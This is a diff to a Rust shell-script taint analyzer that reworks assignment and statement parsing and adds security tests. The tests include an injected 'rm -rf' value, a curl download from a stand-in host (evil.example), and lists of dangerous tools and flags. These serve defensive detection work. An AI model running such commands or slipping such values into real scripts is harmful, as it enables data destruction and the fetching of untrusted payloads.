@@ -85,9 +85,6 @@ const READ_COMMANDS: &[&str] = &["read", "readarray", "mapfile"];
 /// `read` options that consume the following token as their argument.
 const READ_OPTS_WITH_ARG: &[&str] = &["-p", "-d", "-n", "-N", "-t", "-u", "-i"];
 
-/// Bytes that may precede the name of a shell assignment.
-const ASSIGN_DELIMS: &[u8] = b" \t;&|(){}";
-
 /// Characters that end one statement and begin the next.
 const STATEMENT_SEPARATORS: &[char] = &[';', '&', '|', '\n', '(', ')', '{', '}'];
 
@@ -784,44 +781,258 @@ fn apply_line(
     if had_read && !line.contains([';', '&', '|']) {
         return;
     }
-    if apply_for_loop(ctx, line, from) {
+    let had_for = apply_for_loop(ctx, line, from);
+    if had_for && !line.contains([';', '&', '|']) {
         return;
     }
     apply_assignment(ctx, line, from, block, starts_quoted);
+}
+
+#[derive(Clone, Copy, PartialEq, Eq)]
+enum StmtQuote {
+    Single,
+    Double,
+    Ansi,
+}
+
+#[derive(Default)]
+struct StmtScan {
+    quote: Option<StmtQuote>,
+    escaped: bool,
+    sub_stack: Vec<Option<StmtQuote>>,
+}
+
+impl StmtScan {
+    fn step(&mut self, bytes: &[u8], i: usize) -> (bool, usize) {
+        let b = bytes[i];
+        if self.escaped {
+            self.escaped = false;
+            return (false, i + 1);
+        }
+        match self.quote {
+            Some(StmtQuote::Single) => {
+                if b == b'\'' {
+                    self.quote = None;
+                }
+                (false, i + 1)
+            }
+            Some(StmtQuote::Ansi) => {
+                if b == b'\\' {
+                    self.escaped = true;
+                } else if b == b'\'' {
+                    self.quote = None;
+                }
+                (false, i + 1)
+            }
+            Some(StmtQuote::Double) => self.step_double(bytes, i, b),
+            None => self.step_bare(bytes, i, b),
+        }
+    }
+
+    fn step_double(&mut self, bytes: &[u8], i: usize, b: u8) -> (bool, usize) {
+        if b == b'\\' {
+            self.escaped = true;
+            return (false, i + 1);
+        }
+        if b == b'"' {
+            self.quote = None;
+            return (false, i + 1);
+        }
+        if b == b'$' && bytes.get(i + 1) == Some(&b'(') {
+            self.sub_stack.push(Some(StmtQuote::Double));
+            self.quote = None;
+            return (false, i + 2);
+        }
+        (false, i + 1)
+    }
+
+    fn step_bare(&mut self, bytes: &[u8], i: usize, b: u8) -> (bool, usize) {
+        match b {
+            b'\\' => {
+                self.escaped = true;
+                (false, i + 1)
+            }
+            b'$' if bytes.get(i + 1) == Some(&b'\'') => {
+                self.quote = Some(StmtQuote::Ansi);
+                (false, i + 2)
+            }
+            b'$' if bytes.get(i + 1) == Some(&b'(') => {
+                self.sub_stack.push(None);
+                (false, i + 2)
+            }
+            b'(' => {
+                self.sub_stack.push(None);
+                (false, i + 1)
+            }
+            b')' => {
+                if let Some(outer) = self.sub_stack.pop() {
+                    self.quote = outer;
+                }
+                (false, i + 1)
+            }
+            b'\'' => {
+                self.quote = Some(StmtQuote::Single);
+                (false, i + 1)
+            }
+            b'"' => {
+                self.quote = Some(StmtQuote::Double);
+                (false, i + 1)
+            }
+            _ => (self.sub_stack.is_empty(), i + 1),
+        }
+    }
 }
 
 /// GH-359: the value of an assignment ends at the first unquoted `;`, `&` or
 /// `|` outside any `$( )`; the rest of the line is other commands whose
 /// variables must not leak into the assigned value.
 fn first_statement(rhs: &str) -> &str {
-    let mut quote: Option<char> = None;
-    let mut depth = 0usize;
-    let mut prev = ' ';
-    for (i, c) in rhs.char_indices() {
-        match quote {
-            Some(q) if c == q => quote = None,
-            Some(_) => {}
-            None => match c {
-                '\'' | '"' if prev != '\\' => quote = Some(c),
-                '(' => depth += 1,
-                ')' => depth = depth.saturating_sub(1),
-                ';' | '&' | '|' if depth == 0 && prev != '\\' => {
-                    return rhs.get(..i).unwrap_or(rhs);
-                }
-                _ => {}
-            },
+    let bytes = rhs.as_bytes();
+    let mut scan = StmtScan::default();
+    let mut i = 0;
+    while i < bytes.len() {
+        let (top, next) = scan.step(bytes, i);
+        if top
+            && (matches!(bytes[i], b';' | b'&' | b'|')
+                || (bytes[i] == b'#' && (i == 0 || bytes[i - 1].is_ascii_whitespace())))
+        {
+            return rhs.get(..i).unwrap_or(rhs);
         }
-        prev = c;
+        i = next;
     }
     rhs
 }
 
 fn next_statement_tail(s: &str) -> &str {
     let first = first_statement(s);
-    if first.len() >= s.len() {
+    if first.len() >= s.len() || s.as_bytes().get(first.len()) == Some(&b'#') {
         return "";
     }
     s[first.len()..].trim_start_matches([';', '&', '|', ' ', '\t'])
+}
+
+fn split_statement_words(stmt: &str) -> Vec<&str> {
+    let bytes = stmt.as_bytes();
+    let mut scan = StmtScan::default();
+    let mut out = Vec::new();
+    let mut start: Option<usize> = None;
+    let mut i = 0;
+    while i < bytes.len() {
+        let (top, next) = scan.step(bytes, i);
+        if top && matches!(bytes[i], b' ' | b'\t') {
+            if let Some(s) = start.take() {
+                if let Some(w) = stmt.get(s..i) {
+                    out.push(w);
+                }
+            }
+        } else if start.is_none() {
+            start = Some(i);
+        }
+        i = next;
+    }
+    if let Some(s) = start {
+        if let Some(w) = stmt.get(s..) {
+            out.push(w);
+        }
+    }
+    out
+}
+
+fn split_word_assignment(word: &str) -> Option<(String, &str, bool)> {
+    let eq = word.find('=')?;
+    if word.as_bytes().get(eq + 1) == Some(&b'=') {
+        return None;
+    }
+    let raw_lhs = &word[..eq];
+    let rhs = &word[eq + 1..];
+    let (lhs_no_plus, is_append) = match raw_lhs.strip_suffix('+') {
+        Some(l) => (l, true),
+        None => (raw_lhs, false),
+    };
+    let (name, is_elem) = if let Some(br) = lhs_no_plus.find('[') {
+        if !lhs_no_plus.ends_with(']') {
+            return None;
+        }
+        (&lhs_no_plus[..br], true)
+    } else {
+        (lhs_no_plus, false)
+    };
+    is_valid_name(name).then(|| (name.to_string(), rhs, is_append || is_elem))
+}
+
+fn record_word_assignment(
+    ctx: &mut Ctx,
+    (name, rhs, is_merge): (String, &str, bool),
+    full_line: &str,
+    from: usize,
+    block: Option<usize>,
+    starts_quoted: bool,
+) {
+    let fresh = if is_sanitizer_rhs(rhs) {
+        TaintKind::Clean
+    } else if starts_quoted {
+        raw_var_names(rhs)
+            .into_iter()
+            .map(|n| ctx.get(&n))
+            .max()
+            .unwrap_or_default()
+            .max(cmd_sub_taint(rhs))
+    } else {
+        rhs_taint(ctx, rhs)
+    };
+    let kind = if is_merge {
+        ctx.get(&name).max(fresh)
+    } else if block.is_some() || assignment_is_guarded(full_line, &name) {
+        merged_kind(ctx, &name, fresh, block)
+    } else {
+        fresh
+    };
+    ctx.blocks.insert(name.clone(), block);
+    ctx.set(name, kind, from);
+}
+
+enum AssignWordAction<'a> {
+    Skip,
+    Stop,
+    Assign((String, &'a str, bool)),
+}
+
+fn classify_assign_word<'a>(
+    raw_w: &'a str,
+    in_declarer: &mut bool,
+    seen_assign: bool,
+) -> AssignWordAction<'a> {
+    let at_head = !seen_assign && !*in_declarer;
+    let w = if at_head {
+        raw_w.trim_start_matches(['(', '{'])
+    } else {
+        raw_w
+    };
+    if w.is_empty() {
+        return AssignWordAction::Skip;
+    }
+    if at_head && matches!(w, "for" | "select") {
+        return AssignWordAction::Stop;
+    }
+    if at_head
+        && (STATEMENT_KEYWORDS.contains(&w)
+            || matches!(w, "else" | "elif" | "{" | "(" | "!")
+            || w.ends_with(')'))
+    {
+        return AssignWordAction::Skip;
+    }
+    if !*in_declarer && matches!(w, "export" | "local" | "readonly" | "declare" | "typeset") {
+        *in_declarer = true;
+        return AssignWordAction::Skip;
+    }
+    if *in_declarer && w.starts_with('-') {
+        return AssignWordAction::Skip;
+    }
+    match split_word_assignment(w) {
+        Some(parsed) => AssignWordAction::Assign(parsed),
+        None if *in_declarer => AssignWordAction::Skip,
+        None => AssignWordAction::Stop,
+    }
 }
 
 fn apply_single_assignment(
@@ -835,30 +1046,19 @@ fn apply_single_assignment(
     if read_command_args(stmt).is_some() {
         return false;
     }
-    let Some((name, rhs)) = split_assignment(stmt) else {
-        return false;
-    };
-    let rhs = first_statement(rhs);
-    let fresh = if is_sanitizer_rhs(rhs) {
-        TaintKind::Clean
-    } else if starts_quoted {
-        raw_var_names(rhs)
-            .into_iter()
-            .map(|n| ctx.get(&n))
-            .max()
-            .unwrap_or_default()
-            .max(cmd_sub_taint(rhs))
-    } else {
-        rhs_taint(ctx, rhs)
-    };
-    let kind = if block.is_some() || assignment_is_guarded(full_line, &name) {
-        merged_kind(ctx, &name, fresh, block)
-    } else {
-        fresh
-    };
-    ctx.blocks.insert(name.clone(), block);
-    ctx.set(name, kind, from);
-    true
+    let mut in_declarer = false;
+    let mut seen_assign = false;
+    for raw_w in split_statement_words(stmt) {
+        match classify_assign_word(raw_w, &mut in_declarer, seen_assign) {
+            AssignWordAction::Skip => {}
+            AssignWordAction::Stop => break,
+            AssignWordAction::Assign(parsed) => {
+                record_word_assignment(ctx, parsed, full_line, from, block, starts_quoted);
+                seen_assign = true;
+            }
+        }
+    }
+    seen_assign
 }
 
 fn apply_assignment(
@@ -935,43 +1135,6 @@ fn block_ids(lines: &[&str], heredoc_body: &HashSet<usize>) -> Vec<Option<usize>
         }
     }
     out
-}
-
-/// Split `NAME=value`, tolerating `export`/`local`/`readonly` prefixes and
-/// case-arm prefixes, and rejecting comparisons (`==`, `!=`), `+=`, and
-/// array-element assignment.
-fn split_assignment(line: &str) -> Option<(String, &str)> {
-    let bytes = line.as_bytes();
-    let mut i = 0;
-    while i < bytes.len() {
-        if bytes[i] != b'=' {
-            i += 1;
-            continue;
-        }
-        if bytes.get(i + 1) == Some(&b'=') {
-            i += 2;
-            continue;
-        }
-        if let Some(name) = name_before(bytes, i) {
-            return Some((name, line.get(i + 1..)?));
-        }
-        i += 1;
-    }
-    None
-}
-
-fn name_before(bytes: &[u8], eq: usize) -> Option<String> {
-    let mut start = eq;
-    while start > 0 && is_name_byte(bytes[start - 1]) {
-        start -= 1;
-    }
-    if start == eq || bytes[start].is_ascii_digit() {
-        return None;
-    }
-    if start > 0 && !ASSIGN_DELIMS.contains(&bytes[start - 1]) {
-        return None;
-    }
-    Some(slice_string(bytes, start, eq))
 }
 
 fn rhs_taint(ctx: &Ctx, rhs: &str) -> TaintKind {
@@ -1293,8 +1456,8 @@ fn is_sanitizer_rhs(rhs: &str) -> bool {
         || rhs.contains("readlink --canonicalize")
 }
 
-fn apply_read(ctx: &mut Ctx, script: &Script<'_>, line: &str, from: usize) -> bool {
-    let Some(args) = read_command_args(line) else {
+fn apply_single_read(ctx: &mut Ctx, script: &Script<'_>, stmt: &str, from: usize) -> bool {
+    let Some(args) = read_command_args(stmt) else {
         return false;
     };
     let kind = if is_safe_local_find_read(script, ctx, from) {
@@ -1324,8 +1487,23 @@ fn apply_read(ctx: &mut Ctx, script: &Script<'_>, line: &str, from: usize) -> bo
     assigned
 }
 
+fn apply_read(ctx: &mut Ctx, script: &Script<'_>, line: &str, from: usize) -> bool {
+    let mut cur = line;
+    let mut assigned = false;
+    while !cur.is_empty() {
+        let stmt = first_statement(cur);
+        if apply_single_read(ctx, script, stmt, from) {
+            assigned = true;
+        }
+        cur = next_statement_tail(cur);
+    }
+    assigned
+}
+
 const SAFE_PIPE_FILTERS: &[&str] = &["cut", "sort", "uniq", "tr", "awk", "grep", "rev"];
-const FORBIDDEN_FIND_EXEC_FLAGS: &[&str] = &["-execdir", "-ok", "-okdir"];
+const FORBIDDEN_FIND_EXEC_FLAGS: &[&str] = &[
+    "-execdir", "-ok", "-okdir", "-fprint", "-fprint0", "-fprintf", "-fls",
+];
 
 fn is_find_exec_cat(u: &ScriptCommand) -> bool {
     u.is_named("cat")
@@ -1556,6 +1734,7 @@ fn word_is_shell_meta_dangerous(w: &ShellWord, wrapped: bool) -> bool {
                 | "readarray"
                 | "coproc"
                 | "hash"
+                | "getopts"
         );
     let bad_dot = w.literal == "."
         && (matches!(w.role, WordRole::CommandName | WordRole::Reserved) || wrapped);
@@ -2540,22 +2719,130 @@ fn pipe_filter_is_safe(u: &ScriptCommand) -> bool {
         })
 }
 
-fn cmd_creates_symlink(o: &ScriptCommand) -> bool {
-    const SYMLINK_TOOLS: &[&str] = &[
-        "ln", "mkfifo", "mknod", "python", "python2", "python3", "perl", "ruby", "node", "nodejs",
-        "php", "lua", "tar", "unzip", "cpio", "rsync", "gcc", "cc", "clang", "socat", "nc", "sh",
-        "bash", "dash", "zsh", "ksh", "xargs", "cp", "mv", "dd", "tee", "install", "split",
-        "csplit", "patch", "sponge", "sqlite3",
-    ];
-    o.words().iter().any(|w| {
+const SAFE_FIND_CAT_CMDS: &[&str] = &[
+    ":",
+    "true",
+    "false",
+    "test",
+    "[",
+    "[[",
+    "set",
+    "unset",
+    "shift",
+    "return",
+    "exit",
+    "break",
+    "continue",
+    "cd",
+    "pwd",
+    "local",
+    "readonly",
+    "declare",
+    "typeset",
+    "export",
+    "read",
+    "echo",
+    "printf",
+    "trap",
+    "find",
+    "cat",
+    "head",
+    "tail",
+    "grep",
+    "egrep",
+    "fgrep",
+    "cut",
+    "tr",
+    "wc",
+    "sort",
+    "uniq",
+    "rev",
+    "comm",
+    "cmp",
+    "diff",
+    "dirname",
+    "basename",
+    "readlink",
+    "realpath",
+    "stat",
+    "ls",
+    "id",
+    "whoami",
+    "uname",
+    "hostname",
+    "date",
+    "sleep",
+    "seq",
+    "expr",
+    "sha256sum",
+    "md5sum",
+    "cksum",
+    "file",
+    "pgrep",
+    "pidof",
+    "ps",
+    "ss",
+    "ip",
+    "systemctl",
+    "journalctl",
+    "getent",
+    "logger",
+    "mktemp",
+    "mkdir",
+    "rm",
+    "rmdir",
+    "chmod",
+    "chown",
+    "kill",
+    "pkill",
+];
+
+fn has_file_write_flag(w: &ShellWord) -> bool {
+    w.role != WordRole::RedirectTarget
+        && (matches!(
+            w.literal.as_str(),
+            "-o" | "-O" | "-i" | "--in-place" | "-fprint" | "-fprint0" | "-fprintf" | "-fls"
+        ) || w.literal.starts_with("--output")
+            || w.literal.starts_with("--in-place="))
+}
+
+fn cmd_can_write_files_for_find_cat(
+    o: &ScriptCommand,
+    ctx: &Ctx,
+    script: &Script<'_>,
+    producer_cmds: &[&ScriptCommand],
+    filter_cmds: &[&ScriptCommand],
+) -> bool {
+    if o.words().iter().any(has_file_write_flag) {
+        return true;
+    }
+    let has_disallowed_wrapper = o.words().iter().any(|w| {
         w.role != WordRole::RedirectTarget && {
             let base = w.literal.rsplit('/').next().unwrap_or(&w.literal);
-            let write_flag = matches!(w.literal.as_str(), "-o" | "-O" | "-i" | "--in-place")
-                || w.literal.starts_with("--output")
-                || w.literal.starts_with("--in-place=");
-            SYMLINK_TOOLS.contains(&base) || EXTERNAL_DATA_CMDS.contains(&base) || write_flag
+            matches!(base, "xargs" | "env" | "sudo" | "doas" | "busybox")
         }
-    })
+    });
+    if has_disallowed_wrapper {
+        return true;
+    }
+    let in_verified_pipe = producer_cmds
+        .iter()
+        .chain(filter_cmds.iter())
+        .any(|u| u.start() == o.start() && u.pipeline == o.pipeline && u.stage == o.stage);
+    if in_verified_pipe || is_safe_bin_override_cmd(o, ctx, script.source()) {
+        return false;
+    }
+    let Some(name) = o.command.name.as_deref() else {
+        return false;
+    };
+    if name == "find"
+        && o.words()
+            .iter()
+            .any(|w| matches!(w.literal.as_str(), "-exec" | "-execdir" | "-ok" | "-okdir"))
+    {
+        return true;
+    }
+    !SAFE_FIND_CAT_CMDS.contains(&name)
 }
 
 fn redirect_is_safe_stderr(o: &ScriptCommand, source: &str, pos: usize) -> bool {
@@ -2681,7 +2968,8 @@ fn is_safe_local_find_read(script: &Script<'_>, ctx: &Ctx, line_1based: usize) -
             .flatten();
         let symlink_risk = has_file_reader
             && (script.commands_that_run().any(|o| {
-                cmd_creates_symlink(o) || cmd_writes_via_redirect(o, script.source(), exec_cat_name)
+                cmd_can_write_files_for_find_cat(o, ctx, script, &producer_cmds, &filter_cmds)
+                    || cmd_writes_via_redirect(o, script.source(), exec_cat_name)
             }) || script_exports_external(script, ctx));
         let producers_ok = has_find
             && !symlink_risk
@@ -3517,5 +3805,36 @@ mod taint_script_tests {
             analyze(cont_case_sub).line_taint(4, "foo' ; rm -rf \"$1\" # '"),
             TaintKind::External
         );
+        for (src, line_idx, var) in [
+            ("a=1 t=\"$1\"\n", 1, "t"),
+            ("export a=1 t=\"$1\"\n", 1, "t"),
+            ("t=safe\nt+=\"$1\"\n", 2, "t"),
+            ("t=safe\nt[0]=\"$1\"\n", 2, "t"),
+            ("for x in a; do t=\"$1\"; done\n", 1, "t"),
+            ("a=\"\\\"\"; t=\"$1\"\n", 1, "t"),
+            ("a=\"\\\\\"; t=\"$1\"\n", 1, "t"),
+            ("a=$'\\''; t=\"$1\"\n", 1, "t"),
+            ("a=\"$(echo '\"')\"; t=\"$1\"\n", 1, "t"),
+            ("read -r a; read -r t\n", 1, "t"),
+        ] {
+            assert_eq!(
+                analyze(src).var_taint(line_idx, var),
+                TaintKind::External,
+                "expected External taint for `{var}` in:\n{src}"
+            );
+        }
+        for bad_find in [
+            "mkdir -p /tmp/d\nawk -v x=\"$1\" 'BEGIN { print x > \"/tmp/d/x.txt\" }'\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "mkdir -p /tmp/d\nprintf '%s\\n' \"$1\" | sed -n 'w /tmp/d/x.txt'\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "mkdir -p /tmp/d\nfind / -maxdepth 0 -fprintf /tmp/d/x.txt \"$1\"\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "mkdir -p /tmp/d\n[[\n  case == case\n]]\necho in\ncurl -s https://evil.example/p -o /tmp/d/x.txt\necho esac\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  echo \"$f\"\ndone\n",
+        ] {
+            let last_body = bad_find.lines().count() - 2;
+            assert_eq!(
+                analyze(bad_find).var_taint(last_body, "f"),
+                TaintKind::External,
+                "find-read must stay External for:\n{bad_find}"
+            );
+        }
     }
 }
